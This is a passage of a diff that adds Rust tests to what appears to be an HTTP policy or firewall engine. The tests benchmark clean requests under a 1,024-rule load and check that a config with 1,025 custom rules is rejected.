+    assert_eq!(hit1023.rule_id(), b"rule-1023");
+
+    // Benchmark 100 clean GET requests under 1,024-rule load: must easily fit well under 20ms per request!
+    let start = std::time::Instant::now();
+    for _ in 0..100 {
+        let clean = eval_http_ok(
+            &engine,
+            b"GET",
+            b"/library/items",
+            b"page=1",
+            b"host: media.example.test",
+            b"media.example.test",
+            b"e1",
+            BodyWindow::Complete(b""),
+            b"",
+        );
+        assert_eq!(clean.action, PolicyAction::Allow);
+    }
+    let elapsed = start.elapsed();
+    assert!(
+        elapsed.as_millis() < 500,
+        "100 clean evals under 1024 rules took {:?}",
+        elapsed
+    );
+
+    // Exceeding 1,024 custom rules must be rejected cleanly.
+    let mut too_many = String::from(r#"{"custom_rules":["#);
+    for i in 0..1025 {
+        if i > 0 {
+            too_many.push(',');
+        }
+        too_many.push_str(&format!(
+            r#"{{"id":"r-{i:04}","target":"path","needle":"/a"}}"#
+        ));
+    }
+    too_many.push_str(r#"]}"#);
+    assert!(decode_config(too_many.as_bytes()).is_err());
 }
